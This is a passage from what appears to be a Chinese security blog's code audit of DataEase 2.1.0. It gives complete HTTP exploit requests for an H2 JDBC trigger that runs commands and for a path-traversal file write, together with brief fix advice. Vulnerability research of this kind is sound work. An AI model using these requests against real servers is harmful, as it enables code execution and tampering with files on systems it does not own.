+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240927162515451.png" srcset="/img/loading.gif" lazyload alt="image-20240927162515451"></p>
+<p>创建jdbc链接</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240927163919812.png" srcset="/img/loading.gif" lazyload alt="image-20240927163919812"></p>
+<p>这里会调用h2</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240927163935850.png" srcset="/img/loading.gif" lazyload alt="image-20240927163935850"></p>
+<p>在这里创建链接</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240927164019483.png" srcset="/img/loading.gif" lazyload alt="image-20240927164019483"></p>
+<p>H2 没有做任何依赖，导致可以执行任意命令</p>
+<h3 id="复现-1"><a href="#复现-1" class="headerlink" title="复现"></a>复现</h3><p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240927164822053.png" srcset="/img/loading.gif" lazyload alt="image-20240927164822053"></p>
+<p>构造恶意数据包</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><code class="hljs java">POST /de2api/datasource/getSchema HTTP/<span class="hljs-number">1.1</span><br>Host: <span class="hljs-number">10.211</span><span class="hljs-number">.55</span><span class="hljs-number">.14</span>:<span class="hljs-number">8100</span><br>Content-Length: <span class="hljs-number">697</span><br>Accept: application/json, text/plain, *<span class="hljs-comment">/*</span><br><span class="hljs-comment">out_auth_platform: default</span><br><span class="hljs-comment">X-DE-TOKEN: eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJ1aWQiOjEsIm9pZCI6MSwiZXhwIjoxNzI3NDI1NzMyfQ.6MKjuIlVOX3gORJW9T9TwDQp59hP3J5DCNnHqiRqLes</span><br><span class="hljs-comment">Accept-Language: zh-CN</span><br><span class="hljs-comment">User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.6261.95 Safari/537.36</span><br><span class="hljs-comment">Content-Type: application/json</span><br><span class="hljs-comment">Origin: http://192.168.108.145:8100</span><br><span class="hljs-comment">Referer: http://192.168.108.145:8100/</span><br><span class="hljs-comment">Accept-Encoding: gzip, deflate, br</span><br><span class="hljs-comment">Connection: close</span><br><span class="hljs-comment"></span><br><span class="hljs-comment">&#123;&quot;id&quot;:&quot;&quot;,&quot;name&quot;:&quot;test&quot;,&quot;description&quot;:&quot;test&quot;,&quot;type&quot;:&quot;h2&quot;,&quot;apiConfiguration&quot;:[],&quot;paramsConfiguration&quot;:[],&quot;enableDataFill&quot;:false,&quot;configuration&quot;:&quot;eyJkYXRhQmFzZSI6IiIsImpkYmMiOiJqZGJjOmgyOm1lbTp0ZXN0O01PREU9TVNTUUxTZXJ2ZXI7aW5pdD1DUkVBVEUgVFJJR0dFUiBVTkFNNCBCRUZPUkUgU0VMRUNUIE9OXG5JTkZPUk1BVElPTl9TQ0hFTUEuVEFCTEVTIEFTICQkIHZvaWQgVU5BTTQoKSB0aHJvd3MgRXhjZXB0aW9ueyBSdW50aW1lLmdldFJ1bnRpbWUoKS5leGVjKFwidG91Y2ggL3RtcC9kZWFkYmVlZlwiKVxcO30kJCIsInVybFR5cGUiOiJqZGJjVXJsIiwic3NoVHlwZSI6InBhc3N3b3JkIiwiZXh0cmFQYXJhbXMiOiIiLCJ1c2VybmFtZSI6IiIsInBhc3N3b3JkIjoiIiwiaG9zdCI6IiIsImF1dGhNZXRob2QiOiIiLCJwb3J0IjowLCJpbml0aWFsUG9vbFNpemUiOjUsIm1pblBvb2xTaXplIjo1LCJtYXhQb29sU2l6ZSI6NSwicXVlcnlUaW1lb3V0IjozMH0=&quot;&#125;</span><br></code></pre></td></tr></table></figure>
+
+<p>成果过滤</p>
+<h3 id="修复方案-1"><a href="#修复方案-1" class="headerlink" title="修复方案"></a>修复方案</h3><figure class="highlight n1ql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs n1ql">对jdbc的<span class="hljs-keyword">CREATE</span> <span class="hljs-keyword">Trigger</span> 过过滤。<br></code></pre></td></tr></table></figure>
+
+<h2 id="0x04-目录穿越（可忽略）"><a href="#0x04-目录穿越（可忽略）" class="headerlink" title="0x04 目录穿越（可忽略）"></a>0x04 目录穿越（可忽略）</h2><p>后缀写死了，造成不了大危害。</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921152348970.png" srcset="/img/loading.gif" lazyload alt="image-20240921152348970"></p>
+<p>io.dataease.dataset.server.DatasetTreeServer#exportDataset</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921152415482.png" srcset="/img/loading.gif" lazyload alt="image-20240921152415482"></p>
+<p>调用exportCenterManage.addTask</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921152437301.png" srcset="/img/loading.gif" lazyload alt="image-20240921152437301"></p>
+<p>这里直接获取request.getFilename()，没有过滤..&#x2F; 导致可目录穿越。</p>
+<p>进过一系列处理来到</p>
+<p>io.dataease.exportCenter.manage.ExportCenterManage#startDatasetTask</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921152553543.png" srcset="/img/loading.gif" lazyload alt="image-20240921152553543"></p>
+<p>这里会创建文件，由于没有过滤..&#x2F;。导致可以写入到任意路径。</p>
+<h3 id="复现-2"><a href="#复现-2" class="headerlink" title="复现"></a>复现</h3><figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><code class="hljs java">POST /de2api/datasetTree/exportDataset HTTP/<span class="hljs-number">1.1</span><br>Host: <span class="hljs-number">10.211</span><span class="hljs-number">.55</span><span class="hljs-number">.14</span>:<span class="hljs-number">8100</span><br>Content-Length: <span class="hljs-number">135</span><br>Accept: application/json, text/plain, *<span class="hljs-comment">/*</span><br><span class="hljs-comment">out_auth_platform: default</span><br><span class="hljs-comment">X-DE-TOKEN: eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJ1aWQiOjEsIm9pZCI6MSwiZXhwIjoxNzI2OTAwMTc1fQ.NQKikkCXM50NofZcr0WuEJc41_eJVMbdznyBqvb1Ukw</span><br><span class="hljs-comment">Accept-Language: zh-CN</span><br><span class="hljs-comment">User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36</span><br><span class="hljs-comment">Content-Type: application/json</span><br><span class="hljs-comment">Origin: http://10.211.55.14:8100</span><br><span class="hljs-comment">Referer: http://10.211.55.14:8100/</span><br><span class="hljs-comment">Accept-Encoding: gzip, deflate, br</span><br><span class="hljs-comment">Connection: close</span><br><span class="hljs-comment"></span><br><span class="hljs-comment">&#123;&quot;id&quot;:&quot;985189703189925888&quot;,&quot;row&quot;:100000,&quot;filename&quot;:&quot;../../../../../../tmp/deadbeef&quot;,&quot;expressionTree&quot;:&quot;&#123;\&quot;items\&quot;:[],\&quot;logic\&quot;:\&quot;or\&quot;&#125;&quot;&#125;</span><br></code></pre></td></tr></table></figure>
+
+<p>发送数据包</p>
+<p>可以看创建。</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921152820766.png" srcset="/img/loading.gif" lazyload alt="image-20240921152820766"></p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921152935295.png" srcset="/img/loading.gif" lazyload alt="image-20240921152935295"></p>
+<p>创建成功。</p>
+<h3 id="修复方案-2"><a href="#修复方案-2" class="headerlink" title="修复方案"></a>修复方案</h3><p>对..&#x2F;，..\\ 过滤</p>
+
+                
+              </div>
+            
+            <hr/>
+            <div>
+              <div class="post-metas my-3">
+  
+  
+</div>
+
+
+              
+  
+
+  <div class="license-box my-3">
+    <div class="license-title">
+      <div>dataease-2.1.0 代码审计</div>
+      <div>https://unam4.github.io/2025/12/01/dataease-2-1-0-代码审计/</div>
+    </div>
+    <div class="license-meta">
+      
+        <div class="license-meta-item">
+          <div>作者</div>
+          <div>unam4</div>
+        </div>
+      
+      
+        <div class="license-meta-item license-meta-date">
+          <div>发布于</div>
+          <div>2025年12月1日</div>
+        </div>
+      
+      
+      
+        <div class="license-meta-item">
+          <div>许可协议</div>
+          <div>
+            
+              
+              
+                <a class="print-no-link" target="_blank" href="https://creativecommons.org/licenses/by/4.0/">
+                  <span class="hint--top hint--rounded" aria-label="BY - 署名">
+                    <i class="iconfont icon-by"></i>
+                  </span>
+                </a>
+              
+            
+          </div>
+        </div>
+      
+    </div>
+    <div class="license-icon iconfont"></div>
+  </div>
+
+
+
+              
+                <div class="post-prevnext my-3">
+                  <article class="post-prev col-6">
+                    
+                    
+                      <a href="/2025/12/01/hertzbeat-1-6-1-rce/" title="hertzbeat -1.6.1 rce">
+                        <i class="iconfont icon-arrowleft"></i>
+                        <span class="hidden-mobile">hertzbeat -1.6.1 rce</span>
+                        <span class="visible-mobile">上一篇</span>
+                      </a>
+                    
+                  </article>
+                  <article class="post-next col-6">
+                    
+                    
+                      <a href="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/" title="dataease-1.18.24审计">
+                        <span class="hidden-mobile">dataease-1.18.24审计</span>
+                        <span class="visible-mobile">下一篇</span>
+                        <i class="iconfont icon-arrowright"></i>
+                      </a>
+                    
+                  </article>
+                </div>
+              
+            </div>
+
+            
+  
+  
+    <article id="comments" lazyload>
+      
+  <script type="text/javascript">
+    Fluid.utils.loadComments('#comments', function() {
+      var light = 'github-light';
+      var dark = 'github-dark';
+      var schema = document.documentElement.getAttribute('data-user-color-scheme');
+      if (schema === 'dark') {
+        schema = dark;
+      } else {
+        schema = light;
+      }
+      window.UtterancesThemeLight = light;
+      window.UtterancesThemeDark = dark;
+      var s = document.createElement('script');
+      s.setAttribute('src', 'https://utteranc.es/client.js');
+      s.setAttribute('repo', 'unam4/unam4-commect');
+      s.setAttribute('issue-term', 'pathname');
+      
+      s.setAttribute('label', 'utterances');
+      
+      s.setAttribute('theme', schema);
+      s.setAttribute('crossorigin', 'anonymous');
+      document.getElementById('comments').appendChild(s);
+    })
+  </script>
+  <noscript>Please enable JavaScript to view the comments</noscript>
+
+
+    </article>
+  
+
+
+          </article>
+        </div>
+      </div>
+    </div>
+
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+  <aside class="sidebar" style="margin-left: -1rem">
+    <div id="toc">
+  <p class="toc-header">
+    <i class="iconfont icon-list"></i>
+    <span>目录</span>
+  </p>
+  <div class="toc-body" id="toc-body"></div>
+</div>
+
+
+
+  </aside>
+
+
+    </div>
+  </div>
+</div>
+
+
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+
+
+
+
+    
+
+    
+      <a id="scroll-top-button" aria-label="TOP" href="#" role="button">
+        <i class="iconfont icon-arrowup" aria-hidden="true"></i>
+      </a>
+    
+
+    
+      <div class="modal fade" id="modalSearch" tabindex="-1" role="dialog" aria-labelledby="ModalLabel"
+     aria-hidden="true">
+  <div class="modal-dialog modal-dialog-scrollable modal-lg" role="document">
+    <div class="modal-content">
+      <div class="modal-header text-center">
+        <h4 class="modal-title w-100 font-weight-bold">搜索</h4>
+        <button type="button" id="local-search-close" class="close" data-dismiss="modal" aria-label="Close">
+          <span aria-hidden="true">&times;</span>
+        </button>
+      </div>
+      <div class="modal-body mx-3">
+        <div class="md-form mb-5">
+          <input type="text" id="local-search-input" class="form-control validate">
+          <label data-error="x" data-success="v" for="local-search-input">关键词</label>
+        </div>
+        <div class="list-group" id="local-search-result"></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+    
+
+    
+  </main>
+
+  <footer>
+    <div class="footer-inner">
+  
+    <div class="footer-content">
+       <a href="https://hexo.io" target="_blank" rel="nofollow noopener"><span>Hexo</span></a> <i class="iconfont icon-love"></i> <a href="https://github.com/fluid-dev/hexo-theme-fluid" target="_blank" rel="nofollow noopener"><span>Fluid</span></a> 
+    </div>
+  
+  
+    <div class="statistics">
+  
+  
+
+  
+    
+      <span id="busuanzi_container_site_pv" style="display: none">
+        总访问量 
+        <span id="busuanzi_value_site_pv"></span>
+         次
+      </span>
+    
+    
+      <span id="busuanzi_container_site_uv" style="display: none">
+        总访客数 
+        <span id="busuanzi_value_site_uv"></span>
+         人
+      </span>
+    
+    
+  
+</div>
+
+  
+  
+  
+</div>
+
+  </footer>
+
+  <!-- Scripts -->
+  
+  <script  src="https://lib.baomitu.com/nprogress/0.2.0/nprogress.min.js" ></script>
+  <link  rel="stylesheet" href="https://lib.baomitu.com/nprogress/0.2.0/nprogress.min.css" />
+
+  <script>
+    NProgress.configure({"showSpinner":false,"trickleSpeed":100})
+    NProgress.start()
+    window.addEventListener('load', function() {
+      NProgress.done();
+    })
+  </script>
+
+
+<script  src="https://lib.baomitu.com/jquery/3.6.4/jquery.min.js" ></script>
+<script  src="https://lib.baomitu.com/twitter-bootstrap/4.6.1/js/bootstrap.min.js" ></script>
+<script  src="/js/events.js" ></script>
+<script  src="/js/plugins.js" ></script>
+
+
+  <script  src="https://lib.baomitu.com/typed.js/2.0.12/typed.min.js" ></script>
+  <script>
+    (function (window, document) {
+      var typing = Fluid.plugins.typing;
+      var subtitle = document.getElementById('subtitle');
+      if (!subtitle || !typing) {
+        return;
+      }
+      var text = subtitle.getAttribute('data-typed-text');
+      
+        typing(text);
+      
+    })(window, document);
+  </script>
+
+
+
+
+  
+    <script  src="/js/img-lazyload.js" ></script>
+  
+
+
+
+
+  
+<script>
+  Fluid.utils.createScript('https://lib.baomitu.com/tocbot/4.20.1/tocbot.min.js', function() {
+    var toc = jQuery('#toc');
+    if (toc.length === 0 || !window.tocbot) { return; }
+    var boardCtn = jQuery('#board-ctn');
+    var boardTop = boardCtn.offset().top;
+
+    window.tocbot.init(Object.assign({
+      tocSelector     : '#toc-body',
+      contentSelector : '.markdown-body',
+      linkClass       : 'tocbot-link',
+      activeLinkClass : 'tocbot-active-link',
+      listClass       : 'tocbot-list',
+      isCollapsedClass: 'tocbot-is-collapsed',
+      collapsibleClass: 'tocbot-is-collapsible',
+      scrollSmooth    : true,
+      includeTitleTags: true,
+      headingsOffset  : -boardTop,
+    }, CONFIG.toc));
+    if (toc.find('.toc-list-item').length > 0) {
+      toc.css('visibility', 'visible');
+    }
+
+    Fluid.events.registerRefreshCallback(function() {
+      if ('tocbot' in window) {
+        tocbot.refresh();
+        var toc = jQuery('#toc');
+        if (toc.length === 0 || !tocbot) {
+          return;
+        }
+        if (toc.find('.toc-list-item').length > 0) {
+          toc.css('visibility', 'visible');
+        }
+      }
+    });
+  });
+</script>
+
+
+  <script src=https://lib.baomitu.com/clipboard.js/2.0.11/clipboard.min.js></script>
+
+  <script>Fluid.plugins.codeWidget();</script>
+
+
+  
+<script>
+  Fluid.utils.createScript('https://lib.baomitu.com/anchor-js/4.3.1/anchor.min.js', function() {
+    window.anchors.options = {
+      placement: CONFIG.anchorjs.placement,
+      visible  : CONFIG.anchorjs.visible
+    };
+    if (CONFIG.anchorjs.icon) {
+      window.anchors.options.icon = CONFIG.anchorjs.icon;
+    }
+    var el = (CONFIG.anchorjs.element || 'h1,h2,h3,h4,h5,h6').split(',');
+    var res = [];
+    for (var item of el) {
+      res.push('.markdown-body > ' + item.trim());
+    }
+    if (CONFIG.anchorjs.placement === 'left') {
+      window.anchors.options.class = 'anchorjs-link-left';
+    }
+    window.anchors.add(res.join(', '));
+
+    Fluid.events.registerRefreshCallback(function() {
+      if ('anchors' in window) {
+        anchors.removeAll();
+        var el = (CONFIG.anchorjs.element || 'h1,h2,h3,h4,h5,h6').split(',');
+        var res = [];
+        for (var item of el) {
+          res.push('.markdown-body > ' + item.trim());
+        }
+        if (CONFIG.anchorjs.placement === 'left') {
+          anchors.options.class = 'anchorjs-link-left';
+        }
+        anchors.add(res.join(', '));
+      }
+    });
+  });
+</script>
+
+
+  
+<script>
+  Fluid.utils.createScript('https://lib.baomitu.com/fancybox/3.5.7/jquery.fancybox.min.js', function() {
+    Fluid.plugins.fancyBox();
+  });
+</script>
+
+
+  <script>Fluid.plugins.imageCaption();</script>
+
+  <script  src="/js/local-search.js" ></script>
+
+  <script defer src="https://busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js" ></script>
+
+
+
+
+
+<!-- 主题的启动项，将它保持在最底部 -->
+<!-- the boot of the theme, keep it at the bottom -->
+<script  src="/js/boot.js" ></script>
+
+
+  
+
+  <noscript>
+    <div class="noscript-warning">博客在允许 JavaScript 运行的环境下浏览效果更佳</div>
+  </noscript>
+</body>
+</html>
